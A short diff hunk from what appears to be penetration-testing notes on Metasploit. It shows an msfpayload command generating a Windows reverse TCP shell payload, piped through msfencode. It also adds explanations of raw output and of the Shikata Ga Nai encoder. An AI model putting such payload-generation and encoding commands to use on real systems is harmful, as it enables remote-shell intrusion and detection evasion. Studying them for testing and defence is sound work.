@@ -15,4 +15,5 @@ msfpayload windows/shell_reverse_tcp LHOST=127.0.0.1 LPORT=4444 R | msfencode -b
 ```
 - `-b '\x00'` removes null bytes
 - This outputs payload in perl format
-- `'R`
+- `R` outputs raw bytes
+- `-e x86/shikata_ga_nai` selects the *Shikata Ga Nai*
